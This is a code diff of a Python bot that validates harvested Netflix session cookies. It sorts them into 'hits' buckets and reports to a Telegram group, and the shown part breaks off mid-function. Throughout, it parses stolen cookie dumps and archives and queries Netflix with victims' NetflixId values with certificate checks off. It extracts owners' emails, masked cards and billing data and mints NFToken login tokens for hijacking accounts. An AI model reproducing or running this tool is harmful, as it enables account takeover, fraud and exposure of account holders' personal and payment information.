@@ -1,10 +1,12 @@
-import asyncio
+import hashlib
 import html
 import json
 import os
 import queue
 import random
 import re
+import shutil
+import subprocess
 import threading
 import time
 import unicodedata
@@ -16,52 +18,75 @@ import requests
 from urllib3.exceptions import InsecureRequestWarning
 
 try:
-    from telethon import TelegramClient, events
-    from telethon.sessions import StringSession
-    TELETHON_AVAILABLE = True
+    import rarfile
+    RARFILE_AVAILABLE = True
 except Exception:
-    TELETHON_AVAILABLE = False
+    RARFILE_AVAILABLE = False
+
+requests.packages.urllib3.disable_warnings(category=InsecureRequestWarning)
 
 # ----------------------------------------------------------------------
-# Writable storage paths (PermissionError resilient)
+# Configuration & Mount Layout (Render Persistent Disk)
 # ----------------------------------------------------------------------
-def _resolve_data_dir():
-    candidates = [
+DEFAULT_MOUNT_PATH = "/var/data"
+DEFAULT_GROUP_CHAT_ID = -1005996223737
+
+def _env_bool(key, default=False):
+    val = (os.environ.get(key) or "").strip().lower()
+    if not val:
+        return default
+    return val in {"1", "true", "yes", "on"}
+
+def _env_int(key, default, minimum=None, maximum=None):
+    raw = (os.environ.get(key) or "").strip()
+    try:
+        num = int(raw)
+    except Exception:
+        num = default
+    if minimum is not None:
+        num = max(minimum, num)
+    if maximum is not None:
+        num = min(maximum, num)
+    return num
+
+def resolve_mount_path():
+    for cand in (
+        (os.environ.get("RENDER_MOUNT_PATH") or "").strip(),
         (os.environ.get("BOT_DATA_DIR") or "").strip(),
-        (os.environ.get("DATA_DIR") or "").strip(),
-        os.path.join(os.getcwd(), "data"),
-        "/tmp/netflix_bot_data",
-    ]
-    for candidate in candidates:
-        if not candidate:
+        DEFAULT_MOUNT_PATH,
+        os.path.join(os.getcwd(), "mount_data"),
+        "/tmp/render_mount_data",
+    ):
+        if not cand:
             continue
         try:
-            os.makedirs(candidate, exist_ok=True)
-            probe = os.path.join(candidate, f".write_test_{os.getpid()}")
+            os.makedirs(cand, exist_ok=True)
+            probe = os.path.join(cand, f".probe_{os.getpid()}")
             with open(probe, "w", encoding="utf-8") as f:
                 f.write("ok")
             os.remove(probe)
-            return candidate
+            return cand
         except Exception:
             continue
     return "/tmp"
 
-DATA_DIR = _resolve_data_dir()
-RESULTS_DIR = os.path.join(DATA_DIR, "Results")
-WORK_DIR = os.path.join(DATA_DIR, "work")
-COOKIES_DIR = os.path.join(DATA_DIR, "cookies")
-FAILED_DIR = os.path.join(DATA_DIR, "failed")
-BROKEN_DIR = os.path.join(DATA_DIR, "broken")
-BOT_CACHE_FILE = os.path.join(RESULTS_DIR, "bot_hits_cache.json")
-SEEN_MSG_FILE = os.path.join(RESULTS_DIR, "seen_source_messages.json")
-PROXY_FILE = os.path.join(DATA_DIR, "proxy.txt")
+MOUNT_PATH = resolve_mount_path()
+INBOX_DIR = os.path.join(MOUNT_PATH, "inbox")
+HITS_DIR = os.path.join(MOUNT_PATH, "hits")
+BUCKETS_DIR = os.path.join(MOUNT_PATH, "buckets")
+FREE_DIR = os.path.join(BUCKETS_DIR, "free")
+HOLD_DIR = os.path.join(BUCKETS_DIR, "on_hold")
+DEAD_DIR = os.path.join(BUCKETS_DIR, "dead")
+BROKEN_DIR = os.path.join(BUCKETS_DIR, "broken")
+WORK_DIR = os.path.join(MOUNT_PATH, "work")
+PROXY_FILE = os.path.join(MOUNT_PATH, "proxy.txt")
+HITS_STORE_FILE = os.path.join(HITS_DIR, "hits_store.json")
+STATE_FILE = os.path.join(MOUNT_PATH, "watcher_state.json")
 
-DEFAULT_GROUP_CHAT_ID = -1005996223737
-
-LOGIN_REQUIRED_NETFLIX_COOKIES = ("NetflixId",)
-OPTIONAL_NETFLIX_COOKIES = ("SecureNetflixId", "nfvdid", "OptanonConsent")
-ALL_NETFLIX_COOKIE_NAMES = set(LOGIN_REQUIRED_NETFLIX_COOKIES + OPTIONAL_NETFLIX_COOKIES)
-CANONICAL_NETFLIX_COOKIE_NAMES = {name.lower(): name for name in ALL_NETFLIX_COOKIE_NAMES}
+LOGIN_REQUIRED_COOKIES = ("NetflixId",)
+OPTIONAL_COOKIES = ("SecureNetflixId", "nfvdid", "OptanonConsent")
+ALL_COOKIE_NAMES = set(LOGIN_REQUIRED_COOKIES + OPTIONAL_COOKIES)
+CANONICAL_COOKIE_NAMES = {k.lower(): k for k in ALL_COOKIE_NAMES}
 
 NFTOKEN_API_URL = "https://ios.prod.ftl.netflix.com/iosui/user/15.48"
 NFTOKEN_QUERY_PARAMS = {
@@ -114,19 +139,90 @@ NFTOKEN_HEADERS = {
     "x-netflix.request.client.timezoneid": "Asia/Dhaka",
 }
 
-requests.packages.urllib3.disable_warnings(category=InsecureRequestWarning)
+SPINNER_FRAMES = ("⠋", "⠙", "⠹", "⠸", "⠼", "⠴", "⠦", "⠧", "⠇", "⠏")
+PULSE_FRAMES = ("✨", "⚡", "🔮", "🎬", "🚀")
 
-BOT_CACHE = {}
-BOT_CACHE_LOCK = threading.Lock()
-FILE_IO_LOCK = threading.Lock()
-SEEN_SOURCE_IDS = set()
-FETCH_TRIGGER_EVENT = threading.Event()
-BACKGROUND_STATUS = {"last_fetch": "Never", "last_error": "", "fetched_files": 0, "vault_uploads": 0, "last_cpm": 0}
+IO_LOCK = threading.Lock()
+RUNTIME_STATS = {
+    "mode": "idle",
+    "current_file": "-",
+    "last_cpm": 0,
+    "last_scan": "Never",
+    "last_recheck": "Never",
+    "files_processed": 0,
+    "files_removed": 0,
+    "hits_added": 0,
+    "hits_rechecked": 0,
+    "hits_removed": 0,
+    "bucket_counts": {"free": 0, "on_hold": 0, "dead": 0, "broken": 0},
+}
 
 # ----------------------------------------------------------------------
-# Env helpers
+# Layout & Atomic Storage Helpers
 # ----------------------------------------------------------------------
+def ensure_layout():
+    for path in (
+        MOUNT_PATH, INBOX_DIR, HITS_DIR, BUCKETS_DIR,
+        FREE_DIR, HOLD_DIR, DEAD_DIR, BROKEN_DIR, WORK_DIR,
+    ):
+        os.makedirs(path, exist_ok=True)
+    if not os.path.exists(PROXY_FILE):
+        atomic_write_bytes(PROXY_FILE, b"# ip:port or http://user:pass@ip:port\n")
+    if not os.path.exists(HITS_STORE_FILE):
+        atomic_write_bytes(HITS_STORE_FILE, b"{}")
+    if not os.path.exists(STATE_FILE):
+        atomic_write_bytes(STATE_FILE, b"{}")
+
+def atomic_write_bytes(path, data):
+    with IO_LOCK:
+        parent = os.path.dirname(path) or MOUNT_PATH
+        os.makedirs(parent, exist_ok=True)
+        tmp = os.path.join(parent, f".tmp_{uuid.uuid4().hex}.part")
+        with open(tmp, "wb") as f:
+            f.write(data)
+            f.flush()
+            try:
+                os.fsync(f.fileno())
+            except OSError:
+                pass
+        os.replace(tmp, path)
+
+def append_bucket_entry(bucket_dir, label, content):
+    ts = datetime.now(timezone.utc).strftime("%Y%m%d")
+    out_file = os.path.join(bucket_dir, f"{label}_{ts}.txt")
+    block = f"\n--- [{datetime.now(timezone.utc).isoformat()}] ---\n{content.strip()}\n"
+    with IO_LOCK:
+        os.makedirs(bucket_dir, exist_ok=True)
+        with open(out_file, "a", encoding="utf-8", errors="ignore") as f:
+            f.write(block)
+
+def read_hits_store_fresh():
+    """Always reads directly from disk to avoid stale in-memory cache."""
+    ensure_layout()
+    with IO_LOCK:
+        try:
+            with open(HITS_STORE_FILE, "r", encoding="utf-8") as f:
+                data = json.load(f)
+            return data if isinstance(data, dict) else {}
+        except Exception:
+            return {}
+
+def write_hits_store_fresh(store_dict):
+    atomic_write_bytes(HITS_STORE_FILE, json.dumps(store_dict, ensure_ascii=False, indent=2).encode("utf-8"))
+
+def get_admin_ids():
+    raw = (os.environ.get("ADMIN_IDS") or "").strip()
+    if not raw:
+        return set()
+    return {int(x.strip()) for x in re.split(r"[,\s;]+", raw) if x.strip().isdigit()}
+
+def is_admin(user_id):
+    admins = get_admin_ids()
+    return True if not admins else (user_id in admins)
+
 def get_group_chat_id():
+    if not _env_bool("GROUP_NOTIFY_ENABLED", True):
+        return None
     raw = (os.environ.get("GROUP_CHAT_ID") or "").strip()
     if not raw:
         return DEFAULT_GROUP_CHAT_ID
@@ -135,127 +231,39 @@ def get_group_chat_id():
     except ValueError:
         return DEFAULT_GROUP_CHAT_ID
 
-def get_admin_ids():
-    raw = (os.environ.get("ADMIN_IDS") or "").strip()
-    if not raw:
-        return set()
-    return {int(p.strip()) for p in re.split(r"[,\s;]+", raw) if p.strip().isdigit()}
-
-def is_admin(user_id):
-    admins = get_admin_ids()
-    return True if not admins else (user_id in admins)
-
-def get_render_threads():
-    try:
-        return max(4, min(32, int(os.environ.get("RENDER_THREADS", "12"))))
-    except ValueError:
-        return 12
+def get_threads():
+    return _env_int("RENDER_THREADS", 12, minimum=2, maximum=32)
 
 # ----------------------------------------------------------------------
-# Safe file helpers
+# Cookie Parsing & Extraction
 # ----------------------------------------------------------------------
-def safe_makedirs(path):
-    if not path:
-        return
-    try:
-        os.makedirs(path, exist_ok=True)
-    except PermissionError:
-        fallback = os.path.join("/tmp", os.path.basename(path.rstrip("/\\")) or "data")
-        os.makedirs(fallback, exist_ok=True)
-
-def safe_write_bytes(path, data):
-    with FILE_IO_LOCK:
-        parent = os.path.dirname(path) or DATA_DIR
-        safe_makedirs(parent)
-        tmp_path = os.path.join(parent, f".tmp_{uuid.uuid4().hex}.part")
-        try:
-            with open(tmp_path, "wb") as f:
-                f.write(data)
-                f.flush()
-                try:
-                    os.fsync(f.fileno())
-                except OSError:
-                    pass
-            os.replace(tmp_path, path)
-            return path
-        except PermissionError:
-            try:
-                if os.path.exists(tmp_path):
-                    os.remove(tmp_path)
-            except Exception:
-                pass
-            fallback_path = os.path.join("/tmp", os.path.basename(path) or "output.bin")
-            with open(fallback_path, "wb") as f:
-                f.write(data)
-            return fallback_path
-
-def safe_remove(path):
-    if not path:
-        return
-    try:
-        if os.path.exists(path):
-            os.remove(path)
-    except Exception:
-        pass
-
-def create_base_folders():
-    for folder in (DATA_DIR, RESULTS_DIR, WORK_DIR, COOKIES_DIR, FAILED_DIR, BROKEN_DIR):
-        safe_makedirs(folder)
-    if not os.path.exists(PROXY_FILE):
-        try:
-            safe_write_bytes(PROXY_FILE, b"# ip:port\n")
-        except Exception:
-            pass
-
-# ----------------------------------------------------------------------
-# Cookie & account parsing
-# ----------------------------------------------------------------------
-def _decode_unicode_escape(match):
+def _decode_esc(match):
     try:
         return chr(int(match.group(1), 16))
     except Exception:
         return match.group(0)
 
-def _decode_hex_escape(match):
-    try:
-        return chr(int(match.group(1), 16))
-    except Exception:
-        return match.group(0)
-
-def decode_netflix_value(value):
-    if value is None:
+def decode_val(val):
+    if val is None:
         return None
-    cleaned = html.unescape(str(value))
-    for src, dst in (
-        ("\\x20", " "), ("\\u00A0", " "), ("\\u00a0", " "), ("&nbsp;", " "), ("u00A0", " "),
-        ("\\/", "/"), ('\\"', '"'), ("\\n", " "), ("\\t", " "),
-    ):
-        cleaned = cleaned.replace(src, dst)
-    for _ in range(3):
-        prev = cleaned
-        cleaned = re.sub(r"\\u([0-9a-fA-F]{4})", _decode_unicode_escape, cleaned)
-        cleaned = re.sub(r"\\x([0-9a-fA-F]{2})", _decode_hex_escape, cleaned)
-        cleaned = re.sub(r"(?<!\\)\bu([0-9a-fA-F]{4})(?![0-9a-fA-F])", _decode_unicode_escape, cleaned)
-        cleaned = cleaned.replace("\\\\", "\\")
-        if cleaned == prev:
-            break
-    cleaned = re.sub(r"\s+", " ", cleaned).strip()
-    return cleaned or None
+    s = html.unescape(str(val))
+    for a, b in (("\\x20", " "), ("\\u00A0", " "), ("\\u00a0", " "), ("\\/", "/"), ('\\"', '"')):
+        s = s.replace(a, b)
+    s = re.sub(r"\\u([0-9a-fA-F]{4})", _decode_esc, s)
+    s = re.sub(r"\\x([0-9a-fA-F]{2})", _decode_esc, s)
+    return re.sub(r"\s+", " ", s).strip() or None
 
-def canonicalize_netflix_cookie_name(name):
+def canon_cookie_name(name):
     n = str(name or "").strip()
-    return CANONICAL_NETFLIX_COOKIE_NAMES.get(n.lower(), n)
+    return CANONICAL_COOKIE_NAMES.get(n.lower(), n)
 
-def is_netflix_cookie_entry(domain, name):
-    d = str(domain or "").lower()
-    return canonicalize_netflix_cookie_name(name) in ALL_NETFLIX_COOKIE_NAMES or "netflix." in d
+def is_netflix_cookie(domain, name):
+    return canon_cookie_name(name) in ALL_COOKIE_NAMES or "netflix." in str(domain or "").lower()
 
-def has_required_netflix_cookies(cookie_dict):
-    if not isinstance(cookie_dict, dict):
-        return False
-    return all(decode_netflix_value(cookie_dict.get(k)) for k in LOGIN_REQUIRED_NETFLIX_COOKIES)
+def has_required_cookies(d):
+    return isinstance(d, dict) and all(decode_val(d.get(k)) for k in LOGIN_REQUIRED_COOKIES)
 
-def split_netscape_cookie_columns(line):
+def split_netscape(line):
     s = line.strip()
     if not s or (s.startswith("#") and not s.startswith("#HttpOnly_")):
         return []
@@ -267,250 +275,285 @@ def split_netscape_cookie_columns(line):
     parts = re.split(r"\s+", s, maxsplit=6)
     return parts if len(parts) >= 7 else []
 
-def extract_netscape_cookie_entries(raw_text):
-    entries = []
-    for idx, line in enumerate(raw_text.splitlines()):
-        parts = split_netscape_cookie_columns(line)
-        if len(parts) < 7:
+def parse_netscape_entries(text):
+    out = []
+    for i, line in enumerate(text.splitlines()):
+        p = split_netscape(line)
+        if len(p) < 7:
             continue
-        if parts[1].upper() not in ("TRUE", "FALSE") or parts[3].upper() not in ("TRUE", "FALSE"):
+        if p[1].upper() not in ("TRUE", "FALSE") or p[3].upper() not in ("TRUE", "FALSE"):
             continue
-        if not re.match(r"^-?\d+(?:\.\d+)?$", parts[4].strip()):
+        if not re.match(r"^-?\d+(?:\.\d+)?$", p[4].strip()):
             continue
-        name = canonicalize_netflix_cookie_name(parts[5])
-        if is_netflix_cookie_entry(parts[0], name):
-            entries.append({
-                "domain": parts[0].replace("#HttpOnly_", "", 1),
-                "tail_match": parts[1].upper(),
-                "path": parts[2] or "/",
-                "secure": parts[3].upper(),
-                "expires": parts[4].strip() or "0",
+        name = canon_cookie_name(p[5])
+        if is_netflix_cookie(p[0], name):
+            out.append({
+                "domain": p[0].replace("#HttpOnly_", "", 1),
+                "tail": p[1].upper(),
+                "path": p[2] or "/",
+                "secure": p[3].upper(),
+                "expires": p[4].strip() or "0",
                 "name": name,
-                "value": parts[6],
-                "position": idx,
+                "value": p[6],
+                "pos": i,
             })
-    return entries
+    return out
 
-def extract_json_cookie_entries(content):
+def parse_json_entries(text):
     try:
-        data = json.loads(content)
+        data = json.loads(text)
     except Exception:
         return []
     if isinstance(data, dict):
         data = data.get("cookies") or data.get("items") or [data]
     if not isinstance(data, list):
         return []
-    entries = []
-    for idx, c in enumerate(data):
+    out = []
+    for i, c in enumerate(data):
         if not isinstance(c, dict):
             continue
-        name = canonicalize_netflix_cookie_name(c.get("name", ""))
+        name = canon_cookie_name(c.get("name", ""))
         domain = str(c.get("domain", ""))
-        if is_netflix_cookie_entry(domain, name):
-            entries.append({
+        if is_netflix_cookie(domain, name):
+            out.append({
                 "domain": domain,
-                "tail_match": "TRUE" if domain.startswith(".") else "FALSE",
+                "tail": "TRUE" if domain.startswith(".") else "FALSE",
                 "path": c.get("path", "/"),
                 "secure": "TRUE" if c.get("secure", False) else "FALSE",
                 "expires": str(c.get("expirationDate", c.get("expiration", 0))),
                 "name": name,
                 "value": str(c.get("value", "")),
-                "position": idx,
+                "pos": i,
             })
-    return entries
+    return out
 
-def extract_raw_cookie_entries(raw_text):
-    pattern = re.compile(
-        rf"(?:['\"])?(?P<name>{'|'.join(sorted((re.escape(n) for n in ALL_NETFLIX_COOKIE_NAMES), key=len, reverse=True))})(?:['\"])?"
+def parse_raw_entries(text):
+    pat = re.compile(
+        rf"(?:['\"])?(?P<name>{'|'.join(sorted((re.escape(n) for n in ALL_COOKIE_NAMES), key=len, reverse=True))})(?:['\"])?"
         r"\s*(?:=|:)\s*(?P<value>\"[^\"]*\"|'[^']*'|[^;\s]+)",
         re.IGNORECASE,
     )
-    entries = []
-    for idx, m in enumerate(pattern.finditer(raw_text)):
-        name = canonicalize_netflix_cookie_name(m.group("name"))
+    out = []
+    for i, m in enumerate(pat.finditer(text)):
+        name = canon_cookie_name(m.group("name"))
         val = m.group("value")
         if len(val) >= 2 and val[0] == val[-1] and val[0] in {"'", '"'}:
             val = val[1:-1]
         else:
             val = val.rstrip(",")
-        entries.append({
-            "domain": ".netflix.com", "tail_match": "TRUE", "path": "/",
+        out.append({
+            "domain": ".netflix.com", "tail": "TRUE", "path": "/",
             "secure": "TRUE" if name == "SecureNetflixId" else "FALSE",
-            "expires": "0", "name": name, "value": val, "position": idx,
+            "expires": "0", "name": name, "value": val, "pos": i,
         })
-    return entries
-
-def cookies_dict_from_netscape(netscape_text):
-    out = {}
-    for line in netscape_text.splitlines():
-        parts = split_netscape_cookie_columns(line)
-        if len(parts) >= 7:
-            name = canonicalize_netflix_cookie_name(parts[5])
-            if is_netflix_cookie_entry(parts[0], name):
-                out[name] = parts[6]
     return out
 
-def build_cookie_bundles_from_entries(entries):
+def cookies_dict_from_netscape(txt):
+    d = {}
+    for line in txt.splitlines():
+        p = split_netscape(line)
+        if len(p) >= 7:
+            name = canon_cookie_name(p[5])
+            if is_netflix_cookie(p[0], name):
+                d[name] = p[6]
+    return d
+
+def build_bundles(entries):
     if not entries:
         return []
     by_name = {}
     for e in entries:
-        if e.get("name"):
-            by_name.setdefault(e["name"], []).append(e)
-    if not by_name:
-        return []
+        by_name.setdefault(e["name"], []).append(e)
     count = len(by_name.get("NetflixId", [])) or max(len(v) for v in by_name.values())
     bundles = []
     for i in range(count):
-        selected = []
+        sel = []
         for items in by_name.values():
             if i < len(items):
-                selected.append(items[i])
+                sel.append(items[i])
             elif len(items) == 1:
-                selected.append(items[0])
-        if not selected:
-            continue
-        selected.sort(key=lambda x: x.get("position", 0))
-        txt = "\n".join(
-            f"{e['domain']}\t{e['tail_match']}\t{e['path']}\t{e['secure']}\t{e['expires']}\t{e['name']}\t{e['value']}"
-            for e in selected
+                sel.append(items[0])
+        sel.sort(key=lambda x: x["pos"])
+        netscape = "\n".join(
+            f"{e['domain']}\t{e['tail']}\t{e['path']}\t{e['secure']}\t{e['expires']}\t{e['name']}\t{e['value']}"
+            for e in sel
         )
-        bundles.append({"index": i + 1, "total": count, "netscape_text": txt, "cookies": cookies_dict_from_netscape(txt)})
+        bundles.append({"netscape": netscape, "cookies": cookies_dict_from_netscape(netscape)})
     return bundles
 
-def extract_netflix_cookie_bundles(content):
-    for fn in (extract_json_cookie_entries, extract_netscape_cookie_entries, extract_raw_cookie_entries):
-        bundles = build_cookie_bundles_from_entries(fn(content))
-        if bundles:
-            return bundles
+def extract_bundles(content):
+    for fn in (parse_json_entries, parse_netscape_entries, parse_raw_entries):
+        b = build_bundles(fn(content))
+        if b:
+            return b
     return []
 
-def extract_first_match(text, patterns, flags=0):
+def cookie_fp(cookies):
+    nid = (decode_val((cookies or {}).get("NetflixId")) or "").strip()
+    return hashlib.sha256(nid.encode("utf-8")).hexdigest()[:16] if nid else ""
+
+# ----------------------------------------------------------------------
+# Archive Extraction (.zip and .rar)
+# ----------------------------------------------------------------------
+def _safe_extract_zip(archive_path, dest_dir):
+    os.makedirs(dest_dir, exist_ok=True)
+    with zipfile.ZipFile(archive_path, "r") as zf:
+        for member in zf.infolist():
+            target = os.path.realpath(os.path.join(dest_dir, member.filename))
+            if not target.startswith(os.path.realpath(dest_dir) + os.sep):
+                continue
+            if member.is_dir():
+                os.makedirs(target, exist_ok=True)
+            else:
+                os.makedirs(os.path.dirname(target), exist_ok=True)
+                with zf.open(member) as src, open(target, "wb") as dst:
+                    shutil.copyfileobj(src, dst)
+
+def _safe_extract_rar(archive_path, dest_dir):
+    os.makedirs(dest_dir, exist_ok=True)
+    if RARFILE_AVAILABLE:
+        try:
+            with rarfile.RarFile(archive_path, "r") as rf:
+                rf.extractall(dest_dir)
+            return
+        except Exception:
+            pass
+    for tool in (
+        ["unrar", "x", "-o+", archive_path, dest_dir],
+        ["7z", "x", "-y", f"-o{dest_dir}", archive_path],
+    ):
+        try:
+            res = subprocess.run(tool, stdout=subprocess.PIPE, stderr=subprocess.PIPE, timeout=120)
+            if res.returncode == 0:
+                return
+        except Exception:
+            continue
+    raise RuntimeError(f"Failed to extract RAR: {archive_path}")
+
+def extract_archive_if_needed(file_path, work_root):
+    low = file_path.lower()
+    if low.endswith(".zip"):
+        out_dir = os.path.join(work_root, f"zip_{uuid.uuid4().hex[:8]}")
+        _safe_extract_zip(file_path, out_dir)
+        return out_dir
+    if low.endswith(".rar"):
+        out_dir = os.path.join(work_root, f"rar_{uuid.uuid4().hex[:8]}")
+        _safe_extract_rar(file_path, out_dir)
+        return out_dir
+    return file_path
+
+# ----------------------------------------------------------------------
+# Account Parsing & Netflix Checker
+# ----------------------------------------------------------------------
+def _match_first(text, patterns):
     for p in patterns:
-        m = re.search(p, text, flags)
+        m = re.search(p, text)
         if m:
-            return decode_netflix_value(m.group(1))
+            return decode_val(m.group(1))
     return None
 
-def parse_boolean_value(val):
-    if isinstance(val, bool):
-        return val
-    if isinstance(val, (int, float)):
-        return bool(val) if val in (0, 1) else None
-    cleaned = decode_netflix_value(val)
-    if not cleaned:
-        return None
-    low = cleaned.strip().lower()
-    return True if low in {"true", "yes", "1", "on"} else (False if low in {"false", "no", "0", "off"} else None)
+def _parse_bool(val):
+    s = (decode_val(val) or "").lower()
+    return True if s in {"true", "yes", "1", "on"} else (False if s in {"false", "no", "0", "off"} else None)
 
-def extract_profile_names(text):
+def extract_profiles(text):
     names = []
     for p in (r'"profileName"\s*:\s*"([^"]+)"', r'"name"\s*:\s*"([^"]+)"'):
         for found in re.findall(p, text):
-            d = decode_netflix_value(found)
+            d = decode_val(found)
             if d and d not in names and len(d) <= 40:
                 names.append(d)
     return ", ".join(names[:8]) if names else None
 
-def extract_info(response_text):
+def extract_account_info(html_text):
+    hold_raw = _match_first(html_text, [r'"holdStatus"\s*:\s*(true|false)', r'"isUserOnHold"\s*:\s*(true|false)'])
+    hold_bool = _parse_bool(hold_raw)
     return {
-        "accountOwnerName": extract_first_match(response_text, [r'"accountOwnerName"\s*:\s*"([^"]+)"', r'"firstName"\s*:\s*"([^"]+)"']),
-        "email": extract_first_match(response_text, [r'"emailAddress"\s*:\s*"([^"]+)"', r'"email"\s*:\s*"([^"]+)"', r'"loginId"\s*:\s*"([^"]+)"']),
-        "countryOfSignup": extract_first_match(response_text, [r'"currentCountry"\s*:\s*"([^"]+)"', r'"countryOfSignup"\s*:\s*"([^"]+)"']),
-        "memberSince": extract_first_match(response_text, [r'"memberSince"\s*:\s*"([^"]+)"']),
-        "nextBillingDate": extract_first_match(response_text, [r'"GrowthNextBillingDate"\s*,\s*"date"\s*:\s*"([^"T]+)T', r'"nextBillingDate"\s*:\s*"([^"]+)"']),
-        "userGuid": extract_first_match(response_text, [r'"userGuid"\s*:\s*"([^"]+)"']),
-        "membershipStatus": extract_first_match(response_text, [r'"membershipStatus"\s*:\s*"([^"]+)"']),
-        "maxStreams": extract_first_match(response_text, [r'"maxStreams"\s*:\s*"?([^",}]+)"?']),
-        "localizedPlanName": extract_first_match(response_text, [r'"localizedPlanName"\s*:\s*"([^"]+)"', r'"planName"\s*:\s*"([^"]+)"']),
-        "planPrice": extract_first_match(response_text, [r'"formattedPlanPrice"\s*:\s*"([^"]+)"', r'"formattedPrice"\s*:\s*"([^"]+)"']),
-        "paymentMethodType": extract_first_match(response_text, [r'"paymentMethodType"\s*:\s*"([^"]+)"', r'"paymentMethod"\s*:\s*"([^"]+)"']),
-        "maskedCard": extract_first_match(response_text, [r'"maskedCard"\s*:\s*"([^"]+)"', r'"paymentMethodLast4"\s*:\s*"([^"]+)"']),
-        "phoneNumber": extract_first_match(response_text, [r'"phoneNumber"\s*:\s*"([^"]+)"']),
-        "videoQuality": extract_first_match(response_text, [r'"videoQuality"\s*:\s*"([^"]+)"', r'"quality"\s*:\s*"([^"]+)"']),
-        "holdStatus": "Yes" if parse_boolean_value(extract_first_match(response_text, [r'"holdStatus"\s*:\s*(true|false)', r'"isUserOnHold"\s*:\s*(true|false)'])) else "No",
-        "emailVerified": "Yes" if parse_boolean_value(extract_first_match(response_text, [r'"emailVerified"\s*:\s*(true|false)'])) else "No",
-        "profilesDisplay": extract_profile_names(response_text),
+        "accountOwnerName": _match_first(html_text, [r'"accountOwnerName"\s*:\s*"([^"]+)"', r'"firstName"\s*:\s*"([^"]+)"']),
+        "email": _match_first(html_text, [r'"emailAddress"\s*:\s*"([^"]+)"', r'"email"\s*:\s*"([^"]+)"']),
+        "countryOfSignup": _match_first(html_text, [r'"currentCountry"\s*:\s*"([^"]+)"', r'"countryOfSignup"\s*:\s*"([^"]+)"']),
+        "memberSince": _match_first(html_text, [r'"memberSince"\s*:\s*"([^"]+)"']),
+        "nextBillingDate": _match_first(html_text, [r'"GrowthNextBillingDate"\s*,\s*"date"\s*:\s*"([^"T]+)T', r'"nextBillingDate"\s*:\s*"([^"]+)"']),
+        "membershipStatus": _match_first(html_text, [r'"membershipStatus"\s*:\s*"([^"]+)"']),
+        "maxStreams": _match_first(html_text, [r'"maxStreams"\s*:\s*"?([^",}]+)"?']),
+        "localizedPlanName": _match_first(html_text, [r'"localizedPlanName"\s*:\s*"([^"]+)"', r'"planName"\s*:\s*"([^"]+)"']),
+        "planPrice": _match_first(html_text, [r'"formattedPlanPrice"\s*:\s*"([^"]+)"', r'"formattedPrice"\s*:\s*"([^"]+)"']),
+        "paymentMethodType": _match_first(html_text, [r'"paymentMethodType"\s*:\s*"([^"]+)"']),
+        "maskedCard": _match_first(html_text, [r'"maskedCard"\s*:\s*"([^"]+)"']),
+        "videoQuality": _match_first(html_text, [r'"videoQuality"\s*:\s*"([^"]+)"']),
+        "holdStatus": "Yes" if hold_bool else "No",
+        "profilesDisplay": extract_profiles(html_text),
     }
 
-def normalize_plan_key(plan_name):
-    if not plan_name:
-        return "unknown"
-    s = "".join(ch for ch in unicodedata.normalize("NFKD", plan_name) if not unicodedata.combining(ch))
-    return re.sub(r"[^\w]+", "_", s.lower(), flags=re.UNICODE).strip("_") or "unknown"
+def norm_key(s):
+    if not s:
+        return ""
+    norm = "".join(c for c in unicodedata.normalize("NFKD", s) if not unicodedata.combining(c))
+    return re.sub(r"[^\w]+", "_", norm.lower()).strip("_")
 
-def derive_plan_info(info, is_subscribed):
-    raw_plan = decode_netflix_value((info or {}).get("localizedPlanName"))
-    if not is_subscribed and not raw_plan:
+def derive_plan(info, subscribed):
+    raw = decode_val((info or {}).get("localizedPlanName"))
+    if not subscribed and not raw:
         return "free", "Free"
-    norm = normalize_plan_key(raw_plan) if raw_plan else ""
-    if "premium" in norm or "4k" in norm or "uhd" in norm:
+    k = norm_key(raw)
+    if "premium" in k or "4k" in k or "uhd" in k:
         return "premium", "Premium"
-    if "standard" in norm and "ad" in norm:
+    if "standard" in k and "ad" in k:
         return "standard_with_ads", "Standard With Ads"
-    if "standard" in norm:
+    if "standard" in k:
         return "standard", "Standard"
-    if "basic" in norm:
+    if "basic" in k:
         return "basic", "Basic"
-    if "mobile" in norm:
+    if "mobile" in k:
         return "mobile", "Mobile"
-    return (norm or "unknown"), (raw_plan or "Unknown")
+    return (k or "unknown"), (raw or "Unknown")
 
-def is_subscribed_account(info):
-    return normalize_plan_key((info or {}).get("membershipStatus")) == "current_member"
+def is_current_member(info):
+    return norm_key((info or {}).get("membershipStatus")) == "current_member"
 
-def parse_localized_date(cleaned):
-    if not cleaned:
-        return None
-    for fmt in ("%Y-%m-%d", "%Y-%m-%dT%H:%M:%S", "%Y-%m-%dT%H:%M:%S.%f"):
+def is_future_billing(info):
+    nb = (info or {}).get("nextBillingDate")
+    if not nb:
+        return False
+    for fmt in ("%Y-%m-%d", "%Y-%m-%dT%H:%M:%S"):
         try:
-            return datetime.strptime(cleaned[:19], fmt[:19])
+            dt = datetime.strptime(nb[:19], fmt)
+            return dt.date() > datetime.now().date()
         except Exception:
             continue
+    return False
+
+def create_nftoken(cookies):
+    nid = decode_val((cookies or {}).get("NetflixId"))
+    if not nid:
+        return None
+    headers = dict(NFTOKEN_HEADERS)
+    headers["Cookie"] = f"NetflixId={nid}"
     try:
-        return datetime.fromisoformat(cleaned.replace("Z", "+00:00"))
+        r = requests.get(NFTOKEN_API_URL, params=NFTOKEN_QUERY_PARAMS, headers=headers, timeout=25, verify=False)
+        if r.status_code != 200:
+            return None
+        data = r.json()
+        tok = ((((data.get("value") or {}).get("account") or {}).get("token") or {}).get("default") or {})
+        token = decode_val(tok.get("token"))
+        if not token:
+            return None
+        exp = tok.get("expires")
+        if isinstance(exp, (int, float)):
+            ts = int(exp)
+            if len(str(abs(ts))) == 13:
+                ts //= 1000
+            exp_str = datetime.fromtimestamp(ts, tz=timezone.utc).strftime("%Y-%m-%d %H:%M:%S UTC")
+        else:
+            exp_str = (datetime.now(timezone.utc) + timedelta(hours=1)).strftime("%Y-%m-%d %H:%M:%S UTC")
+        return {"token": token, "expires_at_utc": exp_str}
     except Exception:
         return None
 
-def is_active_subscription(info):
-    next_billing = (info or {}).get("nextBillingDate")
-    if not next_billing:
-        return False
-    parsed = parse_localized_date(next_billing)
-    return parsed.date() > datetime.now().date() if parsed else False
-
-def get_nftoken_expiry_utc(expires=None):
-    if isinstance(expires, (int, float)):
-        ts = int(expires)
-        if len(str(abs(ts))) == 13:
-            ts //= 1000
-        return datetime.fromtimestamp(ts, tz=timezone.utc).strftime("%Y-%m-%d %H:%M:%S UTC")
-    return (datetime.now(timezone.utc) + timedelta(hours=1)).strftime("%Y-%m-%d %H:%M:%S UTC")
-
-def create_nftoken(cookie_dict, attempts=1):
